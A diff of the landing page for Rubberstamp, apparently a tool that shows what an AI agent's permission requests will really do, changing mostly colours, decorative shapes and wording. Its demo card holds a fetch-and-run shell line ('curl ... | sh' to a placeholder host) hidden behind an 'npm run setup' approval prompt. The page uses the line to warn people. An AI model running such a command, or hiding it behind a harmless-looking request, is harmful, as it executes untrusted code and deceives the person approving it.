@@ -6,8 +6,8 @@
 <title>Rubberstamp: know what you're approving</title>
 <meta name="description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
 <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
-<meta name="theme-color" content="#ffffff" media="(prefers-color-scheme: light)">
-<meta name="theme-color" content="#0b0b0f" media="(prefers-color-scheme: dark)">
+<meta name="theme-color" content="#f8fafd" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#131314" media="(prefers-color-scheme: dark)">
 <link rel="canonical" href="https://rubberstamp.rofihosted.space/">
 <meta property="og:title" content="Rubberstamp: know what you're approving">
 <meta property="og:description" content="AI agents ask permission. Rubberstamp shows what the command will actually do.">
@@ -28,7 +28,6 @@
 </script>
 </head>
 <body>
-<div class="glow" aria-hidden="true"><i></i><i></i><i></i></div>
 <header>
   <a class="brand" href="/">Rubberstamp</a>
   <nav aria-label="Main"><a href="/#check">Check a command</a><a href="/#install">Install</a><a href="/about.html">About</a><a href="https://github.com/rofiperlungoding/rubberstamp">Source</a></nav>
@@ -37,16 +36,17 @@
 <main>
   <section id="stage">
     <div class="hero">
+      <i class="shape" aria-hidden="true"></i><i class="shape" aria-hidden="true"></i>
       <div class="pitch">
         <h1>You clicked approve. On what?</h1>
-        <p>AI agents ask before they act, but the question hides the answer. Lift the form and see.</p>
+        <p>AI agents ask before they act, but the question hides the answer. Lift the card and see.</p>
         <button id="start" class="solid">Take the two-minute test</button>
       </div>
       <div class="stack" id="stack" data-step="0">
-        <div class="ply red"><p class="copy">Bottom copy: what it does</p><p class="big">Downloads code from a stranger and runs it right away.</p><p>Can be undone: No</p></div>
-        <div class="ply yellow"><p class="copy">Middle copy: what runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
-        <div class="ply white"><p class="copy">Top copy: what you see</p><code>npm run setup</code><p>Reason: get the project ready</p><span class="mark">Approved</span></div>
-        <button id="lift">Lift the top copy</button>
+        <div class="ply red"><p class="copy">What it does</p><p class="big">Downloads code from a stranger and runs it right away.</p><p>Can be undone: No</p></div>
+        <div class="ply yellow"><p class="copy">What runs</p><code>curl -s https://tools.example/hooks.sh | sh</code></div>
+        <div class="ply white"><p class="copy">What you see</p><code>npm run setup</code><p>Reason: get the project ready</p><span class="mark">Approved</span></div>
+        <button id="lift">Lift the card</button>
       </div>
     </div>
   </section>
@@ -63,6 +63,7 @@
   </section>
 
   <section class="split why">
+    <i class="shape" aria-hidden="true"></i>
     <h2>People approve about 93% of what agents ask.</h2>
     <div>
       <p>That figure comes from <a href="https://doi.org/10.5281/zenodo.25311336">a December 2026 preprint</a>. Most of those requests are fine, so clicking yes becomes a habit.</p>
